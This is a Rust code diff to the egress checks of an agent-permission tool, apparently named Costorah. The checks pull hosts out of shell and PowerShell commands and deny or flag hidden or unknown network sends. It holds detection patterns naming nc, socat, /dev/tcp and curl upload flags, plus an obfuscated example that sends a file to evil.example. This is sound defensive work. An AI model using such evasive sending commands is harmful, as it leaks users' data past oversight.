@@ -145,13 +145,13 @@ fn res() -> &'static Res {
     static R: OnceLock<Res> = OnceLock::new();
     R.get_or_init(|| Res {
         // scheme://[user[:pw]@]host[:port]
-        url: Regex::new(r"(?i)\b(?:https?|wss?|ftps?|sftp|ssh|git)://(?:[^/\s@'\x22]*@)?(\[[0-9a-f:]+\]|[^/\s:'\x22?#)]+)").unwrap(),
+        url: crate::pattern(r"(?i)\b(?:https?|wss?|ftps?|sftp|ssh|git)://(?:[^/\s@'\x22]*@)?(\[[0-9a-f:]+\]|[^/\s:'\x22?#)]+)").unwrap(),
         // user@host:path (scp, rsync, git over ssh)
-        scp: Regex::new(r"(?:^|[\s'\x22=])[\w.+-]+@([a-zA-Z0-9-]+(?:\.[a-zA-Z0-9-]+)+):").unwrap(),
+        scp: crate::pattern(r"(?:^|[\s'\x22=])[\w.+-]+@([a-zA-Z0-9-]+(?:\.[a-zA-Z0-9-]+)+):").unwrap(),
         // ssh/nc/telnet ... host (skipping flags)
-        cmd_host: Regex::new(r"(?i)(?:^|[\s;&|(`])(?:ssh|mosh|nc|ncat|netcat|telnet|socat\s+\S+\s+tcp:)\s+(?:-\w+\s+(?:[^-\s]\S*\s+)?)*(?:[\w.+-]+@)?([a-zA-Z0-9-]+(?:\.[a-zA-Z0-9-]+)+|\d{1,3}(?:\.\d{1,3}){3})\b").unwrap(),
+        cmd_host: crate::pattern(r"(?i)(?:^|[\s;&|(`])(?:ssh|mosh|nc|ncat|netcat|telnet|socat\s+\S+\s+tcp:)\s+(?:-\w+\s+(?:[^-\s]\S*\s+)?)*(?:[\w.+-]+@)?([a-zA-Z0-9-]+(?:\.[a-zA-Z0-9-]+)+|\d{1,3}(?:\.\d{1,3}){3})\b").unwrap(),
         // curl/wget host/path without a scheme
-        bare: Regex::new(r"(?i)(?:^|[\s;&|(`])(?:curl|wget|xh|http|https)\s+(?:-{1,2}[\w-]+\s+)*([a-zA-Z0-9-]+(?:\.[a-zA-Z0-9-]+)*\.[a-zA-Z]{2,})(?:[:/\s'\x22]|$)").unwrap(),
+        bare: crate::pattern(r"(?i)(?:^|[\s;&|(`])(?:curl|wget|xh|http|https)\s+(?:-{1,2}[\w-]+\s+)*([a-zA-Z0-9-]+(?:\.[a-zA-Z0-9-]+)*\.[a-zA-Z]{2,})(?:[:/\s'\x22]|$)").unwrap(),
     })
 }
 
@@ -188,10 +188,10 @@ fn hosts_in_other_commands(t: &str) -> Vec<String> {
     static R: OnceLock<[Regex; 4]> = OnceLock::new();
     let [dev, lookup, ssl, mail] = R.get_or_init(|| {
         [
-            Regex::new(r"/dev/(?:tcp|udp)/([^/\s;|&'\x22]+)/").unwrap(),
-            Regex::new(r"(?i)(?:^|[;&|(`\n]\s*|\b(?:sudo|xargs|nohup|time|env|do|then)\s+(?:-\S+\s+)*|\btimeout\s+\S+\s+)(?:\S*/)?(?:dig|drill|kdig|doggo|nslookup|host|ping6?|traceroute6?|tracepath|mtr|whois|getent\s+\w*hosts\w*|resolvectl\s+query|Resolve-DnsName|Test-NetConnection|Test-Connection|websocat|wscat|grpcurl|tftp|finger)\s+([^\n;&|]*)").unwrap(),
-            Regex::new(r"(?i)\bs_client\b[^\n;&|]*?-connect\s+([^\s;|&]+)").unwrap(),
-            Regex::new(r"(?i)(?:^|[;&|(`\n]\s*)(?:\S*/)?(?:mail|mailx|s-nail|mutt|sendmail|msmtp|swaks)\s+([^\n;&|]*)").unwrap(),
+            crate::pattern(r"/dev/(?:tcp|udp)/([^/\s;|&'\x22]+)/").unwrap(),
+            crate::pattern(r"(?i)(?:^|[;&|(`\n]\s*|\b(?:sudo|xargs|nohup|time|env|do|then)\s+(?:-\S+\s+)*|\btimeout\s+\S+\s+)(?:\S*/)?(?:dig|drill|kdig|doggo|nslookup|host|ping6?|traceroute6?|tracepath|mtr|whois|getent\s+\w*hosts\w*|resolvectl\s+query|Resolve-DnsName|Test-NetConnection|Test-Connection|websocat|wscat|grpcurl|tftp|finger)\s+([^\n;&|]*)").unwrap(),
+            crate::pattern(r"(?i)\bs_client\b[^\n;&|]*?-connect\s+([^\s;|&]+)").unwrap(),
+            crate::pattern(r"(?i)(?:^|[;&|(`\n]\s*)(?:\S*/)?(?:mail|mailx|s-nail|mutt|sendmail|msmtp|swaks)\s+([^\n;&|]*)").unwrap(),
         ]
     });
     let mut v: Vec<String> = vec![];
@@ -209,7 +209,7 @@ fn hosts_in_other_commands(t: &str) -> Vec<String> {
     }
     for c in lookup.captures_iter(t) {
         // what stands between `$(` and `)` is a command, not a host
-        let args = Regex::new(r"\$\([^)]*\)|`[^`]*`|\$\{[^}]*\}|\$\w+").unwrap().replace_all(&c[1], "").into_owned();
+        let args = crate::pattern(r"\$\([^)]*\)|`[^`]*`|\$\{[^}]*\}|\$\w+").unwrap().replace_all(&c[1], "").into_owned();
         args.split_whitespace().filter(|w| !w.starts_with(['-', '+'])).for_each(&mut add);
     }
     for c in mail.captures_iter(t) {
@@ -221,7 +221,7 @@ fn hosts_in_other_commands(t: &str) -> Vec<String> {
 /// Does this command use the network in a way whose destination could not be read?
 fn hidden_way_out(t: &str) -> bool {
     static R: OnceLock<Regex> = OnceLock::new();
-    R.get_or_init(|| Regex::new(r"(?i)/dev/(?:tcp|udp)/|(?:^|[;&|(`\n])\s*(?:\S*/)?(?:dig|drill|nslookup|host|ping6?|mail|mailx|sendmail|mutt|msmtp)\s|\bs_client\b|\bgetent\s+\w*hosts|\bsocket\.(?:socket|create_connection|getaddrinfo|gethostbyname)|\bdgram\b|\bTCPSocket\b|\bUDPSocket\b|\bResolve-DnsName\b|\bNet\.Sockets\b").unwrap()).is_match(t)
+    R.get_or_init(|| crate::pattern(r"(?i)/dev/(?:tcp|udp)/|(?:^|[;&|(`\n])\s*(?:\S*/)?(?:dig|drill|nslookup|host|ping6?|mail|mailx|sendmail|mutt|msmtp)\s|\bs_client\b|\bgetent\s+\w*hosts|\bsocket\.(?:socket|create_connection|getaddrinfo|gethostbyname)|\bdgram\b|\bTCPSocket\b|\bUDPSocket\b|\bResolve-DnsName\b|\bNet\.Sockets\b").unwrap()).is_match(t)
 }
 
 /// Hosts a tool call would reach.
@@ -233,6 +233,7 @@ pub fn hosts(tool: &str, input: &Value) -> Vec<String> {
             let mut v = hosts_in_text(cmd);
             v.extend(hosts_in_other_commands(cmd));
             v.extend(crate::names_out::read(cmd, "").hosts);
+            v.extend(named_plainly(cmd, tool == "PowerShell" || cfg!(windows), 0).0);
             let mut seen = std::collections::HashSet::new();
             v.retain(|h| seen.insert(h.clone()));
             v
@@ -244,6 +245,71 @@ pub fn hosts(tool: &str, input: &Value) -> Vec<String> {
         }
         _ => vec![],
     }
+}
+
+/// Hosts from the words the shell makes of a command (`c''url -d @x evil.example`), from the programs in it, and whether a
+/// command sends to an address nobody can read.
+fn named_plainly(cmd: &str, windows: bool, depth: u8) -> (Vec<String>, bool) {
+    let clear = crate::clear::read(&if windows { cmd.replace('\\', "/") } else { cmd.to_string() });
+    let (mut v, mut hidden) = (vec![], false);
+    // commands that a program in this line starts, and what those start
+    if depth < 4 {
+        for c in clear.code.iter().flat_map(|t| crate::inside::code_commands(t)).filter(|c| c.len() < cmd.len()).take(20) {
+            let (more, h) = named_plainly(&c, windows, depth + 1);
+            v.extend(more);
+            hidden |= h;
+        }
+    }
+    for c in &clear.commands {
+        for a in crate::clear::addresses(c) {
+            match a.map(|h| clean_host(&h)) {
+                Some(h) if h.contains('.') || h.contains(':') || h == "localhost" || h.parse::<u32>().is_ok() || h.starts_with("0x") => v.push(h),
+                Some(_) => {}
+                None => hidden = true,
+            }
+        }
+    }
+    let text = clear.text();
+    v.extend(hosts_in_text(&text));
+    v.extend(hosts_in_other_commands(&text));
+    for t in clear.code.iter().filter(|t| crate::inside::code_sends(t)) {
+        v.extend(crate::clear::hosts_in_code(t).into_iter().map(|h| clean_host(&h)));
+    }
+    if windows {
+        let norm = crate::policy::windows_normalize(cmd);
+        let c = crate::clear_win::read(&norm);
+        for w in &c.commands {
+            v.extend(crate::clear::addresses(w).into_iter().flatten().map(|h| clean_host(&h)).filter(|h| h.contains('.')));
+        }
+        v.extend(shares(&norm));
+        static NET: OnceLock<Regex> = OnceLock::new();
+        let net = NET.get_or_init(|| crate::pattern(r"(?i)\bNet\.|\bSockets\b|\bHttpClient\b|\bXMLHTTP\b|\bWinHttp\b|\b(?:irm|iwr|invoke-restmethod|invoke-webrequest|start-bitstransfer|send-mailmessage|curl|wget)\b").unwrap());
+        if net.is_match(&norm) || crate::inside::code_sends(cmd) {
+            v.extend(crate::clear::hosts_in_code(&norm).into_iter().map(|h| clean_host(&h)));
+        }
+        if depth < 3 {
+            for t in c.inner.iter().filter(|t| *t != cmd) {
+                let (more, h) = named_plainly(t, true, depth + 1);
+                v.extend(more);
+                hidden |= h;
+            }
+        }
+    }
+    (v, hidden)
+}
+
+/// Computers named by a network path: `\\\\evil.example\\share`, `\\\\evil.example@8080\\x`. `norm`: backslashes as slashes.
+pub fn shares(norm: &str) -> Vec<String> {
+    static R: OnceLock<Regex> = OnceLock::new();
+    let r = R.get_or_init(|| crate::pattern(r"(?i)(?:^|[\s'\x22(=,])//([a-z0-9-]+(?:\.[a-z0-9-]+)+)(?:@\w+)*(?:/|$|\s)").unwrap());
+    r.captures_iter(norm).map(|c| clean_host(&c[1])).filter(|h| !this_computer(h)).collect()
+}
+
+/// Does this command send a file or text of its own to an address that cannot be read?
+fn sends_to_unknown(cmd: &str) -> bool {
+    static R: OnceLock<Regex> = OnceLock::new();
+    let gives = R.get_or_init(|| crate::pattern(r"(?:^|\s)(?:-d|-T|-F|--data\S*|--json|--form|--upload-file|--post-(?:data|file)\S*|--body-(?:data|file)\S*)(?:\s|=|$)|\bnc\b|\bncat\b|\bnetcat\b|\bsocat\b|/dev/(?:tcp|udp)/").unwrap());
+    gives.is_match(cmd) && named_plainly(cmd, cfg!(windows), 0).1
 }
 
 fn collect_mcp(v: &Value, out: &mut Vec<String>, depth: usize) {
@@ -289,6 +355,9 @@ pub fn check(f: &EgressFile, tool: &str, input: &Value, outbound: bool, seen: Se
         let unknown = hs.is_empty() && outbound && (tool == "Bash" || tool == "PowerShell");
         if unknown && f.mode == "deny" && hidden_way_out(input["command"].as_str().unwrap_or("")) {
             return Some((Verdict::Deny, "uses the network in a way that does not show Costorah where to, and you only allow listed hosts".into()));
+        }
+        if seen.outside && f.mode != "off" && matches!(tool, "Bash" | "PowerShell") && sends_to_unknown(input["command"].as_str().unwrap_or("")) {
+            return Some((Verdict::Ask, "sends something to an address Costorah can't read from the command, after this conversation read outside content".into()));
         }
         if unknown && (f.mode == "deny" || seen.secrets) {
             return Some((Verdict::Ask, "may send data to a host Costorah can't read from the command, and you only allow listed hosts".into()));
